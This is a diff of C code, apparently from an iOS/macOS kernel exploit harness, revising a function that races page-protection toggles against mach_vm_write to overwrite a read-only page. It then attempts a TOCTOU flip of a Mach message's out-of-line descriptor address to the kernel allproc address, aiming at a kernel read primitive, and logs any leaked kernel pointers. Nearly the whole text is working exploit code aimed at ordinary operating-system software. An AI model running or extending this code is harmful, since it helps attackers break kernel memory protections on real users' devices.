@@ -36449,256 +36449,239 @@ void r567_ool_corrupt(void) {
         goto done;
     }
 
-    /* Map a page for OOL data that we can SPTM-race write */
-    uint8_t *ool_page = (uint8_t *)mmap(NULL, 0x4000,
-        PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-    if (ool_page == MAP_FAILED) {
-        rlog("mmap for OOL page failed\n");
+    /* Phase 4: SPTM Race with PROVEN Round 517 technique + Mach OOL TOCTOU
+     *
+     * Key insight: Round 517 hits 32-75% by using:
+     * 1. mach_vm_allocate (not mmap)
+     * 2. max_protection set to RW
+     * 3. TWO dedicated race threads toggling mach_vm_protect
+     * 4. Main thread calls mach_vm_write during the race window
+     *
+     * Phase 4a: Prove SPTM race works with this technique
+     * Phase 4b: Use the race to flip OOL descriptor address mid-send
+     */
+
+    /* Allocate page via mach_vm_allocate (like Round 517) */
+    mach_vm_address_t race_page = 0;
+    kr = mach_vm_allocate(mach_task_self(), &race_page, PAGE_SIZE, VM_FLAGS_ANYWHERE);
+    if (kr != KERN_SUCCESS) {
+        rlog("mach_vm_allocate failed: 0x%x\n", kr);
         mach_port_deallocate(mach_task_self(), ool_recv);
         goto done;
     }
 
-    /* Fill with known data */
-    memset(ool_page, 0x41, 0x4000);
-    rlog("OOL data page at %p\n", ool_page);
-
-    /* Make the page read-only so SPTM race can target it */
-    if (mprotect(ool_page, 0x4000, PROT_READ) != 0) {
-        rlog("mprotect(RO) failed: %s\n", strerror(errno));
-    } else {
-        rlog("OOL page is now read-only\n");
+    /* Set max protection to RW so vm_protect toggle works */
+    kr = mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 1,
+                         VM_PROT_READ | VM_PROT_WRITE);
+    if (kr != KERN_SUCCESS) {
+        rlog("set max protection failed: 0x%x\n", kr);
+        mach_vm_deallocate(mach_task_self(), race_page, PAGE_SIZE);
+        mach_port_deallocate(mach_task_self(), ool_recv);
+        goto done;
     }
 
-    /* Phase 4a: Try SPTM race to write allproc address into the OOL page */
-    rlog("\nPhase 4a: SPTM race to write kernel address into OOL page...\n");
+    /* Fill with known data while writable */
+    memset((void *)race_page, 0x41, PAGE_SIZE);
+    rlog("Race page at 0x%llx (mach_vm_allocate, max=RW)\n", (uint64_t)race_page);
+
+    /* Set current protection to READ-only */
+    kr = mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ);
+    if (kr != KERN_SUCCESS) {
+        rlog("set read-only failed: 0x%x\n", kr);
+        mach_vm_deallocate(mach_task_self(), race_page, PAGE_SIZE);
+        mach_port_deallocate(mach_task_self(), ool_recv);
+        goto done;
+    }
+
+    rlog("Page is now READ-only\n");
+
+    /* Start race threads (proven Round 517 technique) */
+    sptm_race_ctx_t ctx_a = { .page = race_page, .running = 1, .core = 0 };
+    sptm_race_ctx_t ctx_b = { .page = race_page, .running = 1, .core = 1 };
+    pthread_t race_thread_a, race_thread_b;
+    pthread_create(&race_thread_a, NULL, sptm_read_thread, &ctx_a);
+    pthread_create(&race_thread_b, NULL, sptm_write_thread, &ctx_b);
+
+    rlog("Started race threads on cores 0 and 1\n");
+
+    /* Phase 4a: Prove the race works */
+    rlog("\nPhase 4a: SPTM race sanity check (500 attempts)...\n");
 
     int race_wins = 0;
-    int race_attempts = 200;
-    uint64_t *target_slot = (uint64_t *)ool_page; /* First 8 bytes */
+    int race_attempts = 500;
+    uint32_t test_val = 0xDEADBEEF;
 
     for (int att = 0; att < race_attempts; att++) {
-        /* Use vm_write to try overwriting the RO page */
-        uint64_t write_val = target_allproc;
-        kr = vm_write(mach_task_self(), (vm_address_t)target_slot,
-            (vm_offset_t)&write_val, sizeof(write_val));
+        kr = mach_vm_write(mach_task_self(), race_page,
+                          (vm_offset_t)&test_val, 4);
         if (kr == KERN_SUCCESS) {
             race_wins++;
-            /* Check if the value was actually written */
-            uint64_t readback;
-            memcpy(&readback, target_slot, 8);
-            if (readback == target_allproc) {
-                rlog("  >>> SPTM RACE WIN at attempt %d! <<<\n", att);
-                rlog("  Wrote allproc addr 0x%llx to OOL page\n",
-                     (unsigned long long)target_allproc);
+            if (race_wins <= 5)
+                rlog("  [attempt %d] vm_write SUCCEEDED on RO page!\n", att);
+        }
+        usleep(100);
+    }
 
-                /* NOW send a Mach message with this OOL data.
-                   The kernel will copy FROM our OOL page, which now
-                   contains the allproc address as data (not as a pointer).
+    rlog("SPTM race: %d/%d vm_write successes (%.1f%%)\n",
+         race_wins, race_attempts, race_wins * 100.0 / race_attempts);
 
-                   But we need the OPPOSITE: we need the OOL descriptor's
-                   ADDRESS field to point to allproc. The descriptor address
-                   is in the message header, not in the OOL data itself.
+    if (race_wins == 0) {
+        rlog("Race failed — stopping race threads and skipping Phase 4b\n");
+        ctx_a.running = 0;
+        ctx_b.running = 0;
+        pthread_join(race_thread_a, NULL);
+        pthread_join(race_thread_b, NULL);
+        mach_vm_deallocate(mach_task_self(), race_page, PAGE_SIZE);
+        mach_port_deallocate(mach_task_self(), ool_recv);
+        goto done;
+    }
 
-                   Different approach: we need a structure where the address
-                   we corrupt IS what the kernel uses to locate the data. */
+    /* Phase 4b: TOCTOU — write allproc address into OOL descriptor address field
+     *
+     * Strategy:
+     * 1. Build mach_msg with OOL descriptor pointing to normal_ool buffer
+     * 2. Place the entire msg struct ON the race page
+     * 3. While race threads toggle the page protection, main thread:
+     *    a. Writes allproc addr over ool.address field via mach_vm_write
+     *    b. Immediately calls mach_msg_send
+     *    c. If the write landed AND the kernel reads before next toggle:
+     *       kernel copies FROM allproc address → kernel read!
+     */
+    rlog("\nPhase 4b: TOCTOU — OOL descriptor address flip during mach_msg_send\n");
 
-                /* Send a message with the race'd page as OOL data,
-                   then receive it and check what kernel gave us */
-                struct {
-                    mach_msg_header_t hdr;
-                    mach_msg_body_t body;
-                    mach_msg_ool_descriptor_t ool;
-                } send_msg;
+    uint8_t *normal_ool = (uint8_t *)malloc(0x1000);
+    memset(normal_ool, 0x42, 0x1000);
 
-                memset(&send_msg, 0, sizeof(send_msg));
-                send_msg.hdr.msgh_bits = MACH_MSGH_BITS_COMPLEX |
-                    MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
-                send_msg.hdr.msgh_size = sizeof(send_msg);
-                send_msg.hdr.msgh_remote_port = ool_recv;
-                send_msg.hdr.msgh_local_port = MACH_PORT_NULL;
-                send_msg.body.msgh_descriptor_count = 1;
-                send_msg.ool.address = ool_page;
-                send_msg.ool.size = 0x1000;
-                send_msg.ool.deallocate = 0;
-                send_msg.ool.copy = MACH_MSG_VIRTUAL_COPY;
-                send_msg.ool.type = MACH_MSG_OOL_DESCRIPTOR;
+    mach_port_t toctou_recv;
+    kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &toctou_recv);
+    if (kr != KERN_SUCCESS) {
+        rlog("mach_port_allocate for toctou_recv failed: 0x%x\n", kr);
+    } else {
+        mach_port_insert_right(mach_task_self(), toctou_recv, toctou_recv,
+            MACH_MSG_TYPE_MAKE_SEND);
 
-                kr = mach_msg(&send_msg.hdr, MACH_SEND_MSG,
-                    sizeof(send_msg), 0, MACH_PORT_NULL,
-                    MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+        int toctou_wins = 0;
+        int toctou_trials = 200;
+
+        /* The msg struct lives on the race page */
+        typedef struct {
+            mach_msg_header_t hdr;
+            mach_msg_body_t body;
+            mach_msg_ool_descriptor_t ool;
+        } ool_msg_t;
+
+        /* Calculate offset of ool.address within the struct */
+        ool_msg_t *msg_ptr = (ool_msg_t *)race_page;
+        mach_vm_address_t addr_field_offset =
+            (mach_vm_address_t)&msg_ptr->ool.address - race_page;
+        rlog("OOL address field at offset %llu within race page\n",
+             (unsigned long long)addr_field_offset);
+
+        for (int trial = 0; trial < toctou_trials; trial++) {
+            /* Make page writable to set up the message */
+            mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0,
+                           VM_PROT_READ | VM_PROT_WRITE);
+
+            memset(msg_ptr, 0, sizeof(*msg_ptr));
+            msg_ptr->hdr.msgh_bits = MACH_MSGH_BITS_COMPLEX |
+                MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
+            msg_ptr->hdr.msgh_size = sizeof(*msg_ptr);
+            msg_ptr->hdr.msgh_remote_port = toctou_recv;
+            msg_ptr->hdr.msgh_local_port = MACH_PORT_NULL;
+            msg_ptr->body.msgh_descriptor_count = 1;
+            msg_ptr->ool.address = normal_ool;
+            msg_ptr->ool.size = 0x1000;
+            msg_ptr->ool.deallocate = 0;
+            msg_ptr->ool.copy = MACH_MSG_VIRTUAL_COPY;
+            msg_ptr->ool.type = MACH_MSG_OOL_DESCRIPTOR;
+
+            /* Set page back to READ-only — race threads will toggle it */
+            mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ);
+
+            /* Try to overwrite the ool.address field with allproc using the race */
+            uint64_t kern_addr = target_allproc;
+            kr = mach_vm_write(mach_task_self(),
+                race_page + addr_field_offset,
+                (vm_offset_t)&kern_addr, sizeof(kern_addr));
+
+            if (kr == KERN_SUCCESS) {
+                /* Address field may now contain allproc! Send the message immediately
+                   before the race threads toggle protection back */
+                kr = mach_msg(&msg_ptr->hdr, MACH_SEND_MSG | MACH_SEND_TIMEOUT,
+                    sizeof(*msg_ptr), 0, MACH_PORT_NULL,
+                    0, MACH_PORT_NULL);
 
                 if (kr == KERN_SUCCESS) {
-                    /* Receive it */
+                    toctou_wins++;
+                    if (toctou_wins <= 10)
+                        rlog("  >>> TOCTOU WIN trial %d! Msg sent with race'd addr <<<\n", trial);
+
+                    /* Receive and scan for kernel data */
                     struct {
                         mach_msg_header_t hdr;
                         mach_msg_body_t body;
                         mach_msg_ool_descriptor_t ool;
                         mach_msg_trailer_t trailer;
                     } recv_msg;
-
                     memset(&recv_msg, 0, sizeof(recv_msg));
-                    kr = mach_msg(&recv_msg.hdr, MACH_RCV_MSG,
-                        0, sizeof(recv_msg), ool_recv,
-                        MACH_MSG_TIMEOUT_NONE, MACH_PORT_NULL);
+                    kr = mach_msg(&recv_msg.hdr, MACH_RCV_MSG | MACH_RCV_TIMEOUT,
+                        0, sizeof(recv_msg), toctou_recv,
+                        100, MACH_PORT_NULL);
 
                     if (kr == KERN_SUCCESS && recv_msg.ool.address) {
-                        uint8_t *kdata = (uint8_t *)recv_msg.ool.address;
-                        rlog("  Received OOL data at %p, size=%u\n",
-                             kdata, recv_msg.ool.size);
-                        /* Check if the data contains our allproc address */
-                        rlog("  First 64 bytes of received OOL data:");
-                        int dlen = recv_msg.ool.size < 64 ? recv_msg.ool.size : 64;
-                        for (int b = 0; b < dlen; b++) {
-                            if (b % 16 == 0) rlog("\n    ");
-                            rlog("%02x ", kdata[b]);
+                        uint8_t *rdata = (uint8_t *)recv_msg.ool.address;
+                        int is_normal = 1;
+                        for (int b = 0; b < 16 && b < (int)recv_msg.ool.size; b++) {
+                            if (rdata[b] != 0x42) { is_normal = 0; break; }
                         }
-                        rlog("\n");
-                        /* Scan for kernel pointers */
-                        for (int b = 0; b + 7 < (int)recv_msg.ool.size; b += 8) {
-                            uint64_t val;
-                            memcpy(&val, kdata + b, 8);
-                            if ((val & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
-                                rlog("  >>> KERNEL PTR in OOL data at off %d: 0x%016llx <<<\n",
-                                     b, (unsigned long long)val);
+                        if (!is_normal) {
+                            rlog("  !!! OOL DATA IS NOT NORMAL (not 0x42) — checking for kernel data\n");
+                            rlog("  First 64 bytes:");
+                            int dlen = recv_msg.ool.size < 64 ? recv_msg.ool.size : 64;
+                            for (int b = 0; b < dlen; b++) {
+                                if (b % 16 == 0) rlog("\n    ");
+                                rlog("%02x ", rdata[b]);
                             }
-                        }
-                        vm_deallocate(mach_task_self(),
-                            (vm_address_t)kdata, recv_msg.ool.size);
-                    }
-                } else {
-                    rlog("  mach_msg send failed: 0x%x\n", kr);
-                }
-
-                break; /* Got one win, stop */
-            }
-        }
-    }
-
-    rlog("SPTM race: %d/%d vm_write successes\n", race_wins, race_attempts);
-
-    /* Phase 4b: Try the REAL TOCTOU — race the OOL descriptor address itself */
-    rlog("\nPhase 4b: TOCTOU on mach_msg OOL descriptor address ---\n");
-    rlog("Strategy: Place msg struct on RO page, SPTM-race to change\n");
-    rlog("ool.address to kernel addr WHILE mach_msg_send is in-flight\n\n");
-
-    /* Map a fresh page for the message struct */
-    uint8_t *msg_page = (uint8_t *)mmap(NULL, 0x4000,
-        PROT_READ | PROT_WRITE, MAP_PRIVATE | MAP_ANONYMOUS, -1, 0);
-    if (msg_page == MAP_FAILED) {
-        rlog("mmap for msg_page failed\n");
-    } else {
-        /* Allocate a normal OOL data buffer (not on RO page) */
-        uint8_t *normal_ool = (uint8_t *)malloc(0x1000);
-        memset(normal_ool, 0x42, 0x1000);
-
-        mach_port_t toctou_recv;
-        kr = mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &toctou_recv);
-        if (kr != KERN_SUCCESS) {
-            rlog("mach_port_allocate for toctou_recv failed\n");
-        } else {
-            mach_port_insert_right(mach_task_self(), toctou_recv, toctou_recv,
-                MACH_MSG_TYPE_MAKE_SEND);
-
-            int toctou_wins = 0;
-
-            for (int trial = 0; trial < 50; trial++) {
-                /* Build message on the page */
-                struct {
-                    mach_msg_header_t hdr;
-                    mach_msg_body_t body;
-                    mach_msg_ool_descriptor_t ool;
-                } *msg_ptr = (void *)msg_page;
-
-                memset(msg_ptr, 0, sizeof(*msg_ptr));
-                msg_ptr->hdr.msgh_bits = MACH_MSGH_BITS_COMPLEX |
-                    MACH_MSGH_BITS(MACH_MSG_TYPE_COPY_SEND, 0);
-                msg_ptr->hdr.msgh_size = sizeof(*msg_ptr);
-                msg_ptr->hdr.msgh_remote_port = toctou_recv;
-                msg_ptr->hdr.msgh_local_port = MACH_PORT_NULL;
-                msg_ptr->body.msgh_descriptor_count = 1;
-                msg_ptr->ool.address = normal_ool;
-                msg_ptr->ool.size = 0x1000;
-                msg_ptr->ool.deallocate = 0;
-                msg_ptr->ool.copy = MACH_MSG_VIRTUAL_COPY;
-                msg_ptr->ool.type = MACH_MSG_OOL_DESCRIPTOR;
-
-                /* Make the page read-only */
-                mprotect(msg_page, 0x4000, PROT_READ);
-
-                /* Race: try to overwrite ool.address with kernel addr
-                   while mach_msg_send reads from it */
-                uint64_t kern_addr = target_allproc;
-                volatile int send_done = 0;
-
-                /* Just try vm_write race without threading — single-shot */
-                kr = vm_write(mach_task_self(),
-                    (vm_address_t)&msg_ptr->ool.address,
-                    (vm_offset_t)&kern_addr, sizeof(kern_addr));
-
-                if (kr == KERN_SUCCESS) {
-                    /* Address was flipped! Now send the message */
-                    kr = mach_msg(&msg_ptr->hdr, MACH_SEND_MSG,
-                        sizeof(*msg_ptr), 0, MACH_PORT_NULL,
-                        0, MACH_PORT_NULL);
-
-                    if (kr == KERN_SUCCESS) {
-                        toctou_wins++;
-                        rlog("  >>> TOCTOU WIN trial %d! Msg sent with kernel addr <<<\n", trial);
-
-                        /* Receive and check */
-                        struct {
-                            mach_msg_header_t hdr;
-                            mach_msg_body_t body;
-                            mach_msg_ool_descriptor_t ool;
-                            mach_msg_trailer_t trailer;
-                        } recv_msg2;
-                        memset(&recv_msg2, 0, sizeof(recv_msg2));
-                        kr = mach_msg(&recv_msg2.hdr, MACH_RCV_MSG,
-                            0, sizeof(recv_msg2), toctou_recv,
-                            0, MACH_PORT_NULL);
-                        if (kr == KERN_SUCCESS && recv_msg2.ool.address) {
-                            uint8_t *rdata = (uint8_t *)recv_msg2.ool.address;
-                            rlog("  Received %u bytes at %p\n",
-                                 recv_msg2.ool.size, rdata);
-                            /* Scan for kernel data */
+                            rlog("\n");
                             int found_kptr = 0;
-                            for (int b = 0; b + 7 < (int)recv_msg2.ool.size; b += 8) {
+                            for (int b = 0; b + 7 < (int)recv_msg.ool.size; b += 8) {
                                 uint64_t val;
                                 memcpy(&val, rdata + b, 8);
                                 if ((val & 0xFFFFFFF000000000ULL) == 0xFFFFFFF000000000ULL) {
                                     found_kptr++;
-                                    if (found_kptr <= 20) {
+                                    if (found_kptr <= 20)
                                         rlog("  >>> KERNEL DATA at off %d: 0x%016llx <<<\n",
                                              b, (unsigned long long)val);
-                                    }
                                 }
                             }
                             if (found_kptr > 0) {
                                 rlog("  >>> TOTAL KERNEL POINTERS IN OOL DATA: %d <<<\n", found_kptr);
                                 rlog("  >>> THIS IS KERNEL READ PRIMITIVE! <<<\n");
                             }
-                            vm_deallocate(mach_task_self(),
-                                (vm_address_t)rdata, recv_msg2.ool.size);
                         }
-                    } else {
-                        rlog("  mach_msg_send with kernel addr failed: 0x%x\n", kr);
+                        vm_deallocate(mach_task_self(),
+                            (vm_address_t)rdata, recv_msg.ool.size);
                     }
                 }
-
-                /* Restore writable for next iteration */
-                mprotect(msg_page, 0x4000, PROT_READ | PROT_WRITE);
             }
-
-            rlog("TOCTOU results: %d/50 wins\n", toctou_wins);
-
-            mach_port_deallocate(mach_task_self(), toctou_recv);
+            usleep(50);
         }
-        free(normal_ool);
-        munmap(msg_page, 0x4000);
+
+        rlog("TOCTOU results: %d/%d wins\n", toctou_wins, toctou_trials);
+        mach_port_deallocate(mach_task_self(), toctou_recv);
     }
 
+    free(normal_ool);
+
+    /* Stop race threads */
+    ctx_a.running = 0;
+    ctx_b.running = 0;
+    pthread_join(race_thread_a, NULL);
+    pthread_join(race_thread_b, NULL);
+
     /* Cleanup */
-    munmap(ool_page, 0x4000);
+    mach_vm_protect(mach_task_self(), race_page, PAGE_SIZE, 0, VM_PROT_READ | VM_PROT_WRITE);
+    mach_vm_deallocate(mach_task_self(), race_page, PAGE_SIZE);
     mach_port_deallocate(mach_task_self(), ool_recv);
 
 done:
